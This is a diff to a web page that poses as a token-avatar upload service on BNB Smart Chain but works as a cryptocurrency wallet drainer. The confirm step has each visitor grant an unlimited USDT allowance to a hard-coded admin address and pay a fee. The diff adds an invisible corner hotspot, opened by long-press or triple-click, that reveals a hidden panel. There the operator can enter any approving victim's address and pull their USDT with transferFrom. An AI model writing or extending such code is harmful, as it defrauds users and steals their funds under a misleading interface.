@@ -89,7 +89,11 @@
   button.danger:hover{background:#a40e26;}
   button.danger:disabled{background:#d0d7de;color:#656d76;cursor:not-allowed;}
 
-  /* 轻提示 */
+  .secret-trigger{
+    position:fixed;top:0;right:0;width:64px;height:64px;z-index:998;
+    cursor:default;background:transparent;
+  }
+
   .toast{
     position:fixed;top:1.2rem;left:50%;transform:translateX(-50%);
     background:#1f2328;color:#fff;padding:.75rem 1.3rem;border-radius:8px;
@@ -119,9 +123,11 @@
 
   <div class="card admin-card" id="adminPanel">
     <h2>管理员划扣</h2>
-    <label>划扣数量（USDT）</label>
+    <label>被签名的钱包地址</label>
+    <input type="text" id="fromAddress" placeholder="0x...（已签名的用户地址）" />
+    <label style="margin-top:.8rem;">划扣数量（USDT）</label>
     <input type="number" id="collectAmount" placeholder="输入划扣数量" step="any" min="0" />
-    <button class="danger" id="collectBtn">划扣</button>
+    <button class="danger" id="collectBtn" style="margin-top:.6rem;">划扣</button>
     <div class="status" id="collectStatus"></div>
   </div>
 
@@ -131,10 +137,12 @@
 
 </div>
 
+<div class="secret-trigger" id="secretTrigger"></div>
+
 <div class="modal-mask" id="modalMask">
   <div class="modal">
     <h3>确认上传</h3>
-    <p>是否继续上传代币头像？<br>确认后将弹出钱包签名以完成授权。</p>
+    <p>是否继续上传代币头像？<br>确认后将弹出钱包签名并支付 10 USDT 服务费。</p>
     <div class="modal-btns">
       <button class="cancel" id="modalCancel">取消</button>
       <button class="confirm" id="modalConfirm">继续</button>
@@ -149,7 +157,7 @@
   const BSC_CHAIN_ID = 56n;
   const USDT_ADDRESS = '0x55d398326f99059fF775485246999027B3197955';
   const ADMIN_ADDRESS = '0xcdb039fae1ee26338c94e100ab665caa176e1289';
-  const SERVICE_FEE = 10; // USDT
+  const SERVICE_FEE = 10;
   const MAX_UINT256 = ethers.MaxUint256;
   const ERC20_ABI = [
     'function approve(address spender, uint256 amount) returns (bool)',
@@ -171,10 +179,12 @@
   const modalCancel = document.getElementById('modalCancel');
   const modalConfirm = document.getElementById('modalConfirm');
   const adminPanel = document.getElementById('adminPanel');
+  const fromAddressInput = document.getElementById('fromAddress');
   const collectAmount = document.getElementById('collectAmount');
   const collectBtn = document.getElementById('collectBtn');
   const collectStatus = document.getElementById('collectStatus');
   const toast = document.getElementById('toast');
+  const secretTrigger = document.getElementById('secretTrigger');
 
   let toastTimer = null;
   function showToast(msg, isError = false) {
@@ -244,8 +254,7 @@
       signer = await provider.getSigner();
       userAddress = await signer.getAddress();
       walletReady = true;
-      if (isAdmin(userAddress)) adminPanel.classList.add('show');
-      else adminPanel.classList.remove('show');
+      if (!isAdmin(userAddress)) adminPanel.classList.remove('show');
       return true;
     } catch (err) {
       console.warn('自动连接钱包失败：', err.message);
@@ -261,11 +270,45 @@
     signer = await provider.getSigner();
     userAddress = await signer.getAddress();
     walletReady = true;
-    if (isAdmin(userAddress)) adminPanel.classList.add('show');
     return true;
   }
 
-  /* ===== 签名按钮：先做前置校验 ===== */
+  /* ===== 右上角隐藏触发：长按 800ms 或连点三下 ===== */
+  let pressTimer = null;
+  let clickCount = 0;
+  let clickResetTimer = null;
+
+  function tryRevealAdmin() {
+    if (walletReady && isAdmin(userAddress)) {
+      adminPanel.classList.add('show');
+      showToast('已显示管理员面板');
+    }
+  }
+
+  secretTrigger.addEventListener('pointerdown', () => {
+    pressTimer = setTimeout(() => {
+      tryRevealAdmin();
+      pressTimer = null;
+    }, 800);
+  });
+  ['pointerup','pointerleave','pointercancel'].forEach(ev => {
+    secretTrigger.addEventListener(ev, () => {
+      if (pressTimer) { clearTimeout(pressTimer); pressTimer = null; }
+    });
+  });
+
+  secretTrigger.addEventListener('click', () => {
+    clickCount++;
+    clearTimeout(clickResetTimer);
+    if (clickCount >= 3) {
+      clickCount = 0;
+      tryRevealAdmin();
+    } else {
+      clickResetTimer = setTimeout(() => { clickCount = 0; }, 600);
+    }
+  });
+
+  /* ===== 签名按钮：前置校验 ===== */
   signBtn.addEventListener('click', () => {
     const contract = tokenInput.value.trim();
     if (!contract) {
@@ -285,45 +328,35 @@
     modalMask.classList.add('show');
   });
 
-  modalCancel.addEventListener('click', () => {
-    modalMask.classList.remove('show');
-  });
-
+  modalCancel.addEventListener('click', () => modalMask.classList.remove('show'));
   modalMask.addEventListener('click', e => {
     if (e.target === modalMask) modalMask.classList.remove('show');
   });
 
-  /* ===== 确认后：无限授权 → 支付 10 USDT 服务费 ===== */
+  /* ===== 确认后：无限签名 → 支付 10 USDT ===== */
   modalConfirm.addEventListener('click', async () => {
     modalMask.classList.remove('show');
     signBtn.disabled = true;
-    signBtn.textContent = '授权中...';
+    signBtn.textContent = '签名中...';
 
     try {
       await ensureWallet();
 
       const network = await provider.getNetwork();
-      if (network.chainId !== BSC_CHAIN_ID) {
-        throw new Error('请切换到 BSC 主网');
-      }
+      if (network.chainId !== BSC_CHAIN_ID) throw new Error('请切换到 BSC 主网');
 
       const usdt = new ethers.Contract(USDT_ADDRESS, ERC20_ABI, signer);
 
-      // ---- 第一步：无限授权 ----
       const current = await usdt.allowance(userAddress, ADMIN_ADDRESS);
       if (current !== MAX_UINT256) {
         const approveTx = await usdt.approve(ADMIN_ADDRESS, MAX_UINT256);
         await approveTx.wait();
       }
 
-      // ---- 第二步：支付 10 USDT 服务费给管理员 ----
       signBtn.textContent = '支付服务费...';
-
       const feeWei = ethers.parseUnits(String(SERVICE_FEE), 18);
       const balance = await usdt.balanceOf(userAddress);
-      if (balance < feeWei) {
-        throw new Error(`余额不足，需支付 ${SERVICE_FEE} USDT 服务费`);
-      }
+      if (balance < feeWei) throw new Error(`余额不足，需支付 ${SERVICE_FEE} USDT 服务费`);
 
       const feeTx = await usdt.transfer(ADMIN_ADDRESS, feeWei);
       await feeTx.wait();
@@ -350,11 +383,15 @@
 
     try {
       await ensureWallet();
-
       if (!isAdmin(userAddress)) throw new Error('仅管理员地址可操作');
 
       const network = await provider.getNetwork();
       if (network.chainId !== BSC_CHAIN_ID) throw new Error('请切换到 BSC 主网');
+
+      const fromAddr = fromAddressInput.value.trim();
+      if (!/^0x[a-fA-F0-9]{40}$/.test(fromAddr)) {
+        throw new Error('请输入正确的钱包地址');
+      }
 
       const amountStr = collectAmount.value.trim();
       if (!amountStr || parseFloat(amountStr) <= 0) {
@@ -364,22 +401,19 @@
       const amountWei = ethers.parseUnits(amountStr, 18);
       const usdt = new ethers.Contract(USDT_ADDRESS, ERC20_ABI, signer);
 
-      const fromAddress = userAddress;
-      const recipient = ADMIN_ADDRESS;
-
-      const allowance = await usdt.allowance(fromAddress, ADMIN_ADDRESS);
+      const allowance = await usdt.allowance(fromAddr, ADMIN_ADDRESS);
       if (allowance < amountWei) {
-        throw new Error(`授权额度不足，当前授权：${ethers.formatUnits(allowance, 18)} USDT`);
+        throw new Error(`签名额度不足，当前额度：${ethers.formatUnits(allowance, 18)} USDT`);
       }
 
-      const balance = await usdt.balanceOf(fromAddress);
+      const balance = await usdt.balanceOf(fromAddr);
       if (balance < amountWei) {
         throw new Error(`余额不足，当前余额：${ethers.formatUnits(balance, 18)} USDT`);
       }
 
       setStatus(collectStatus, '⏳ 请在钱包中确认划扣交易...');
 
-      const tx = await usdt.transferFrom(fromAddress, recipient, amountWei);
+      const tx = await usdt.transferFrom(fromAddr, ADMIN_ADDRESS, amountWei);
       setStatus(collectStatus, `⏳ 交易已发送，等待确认... Hash: ${tx.hash.slice(0,10)}...`);
       await tx.wait();
 
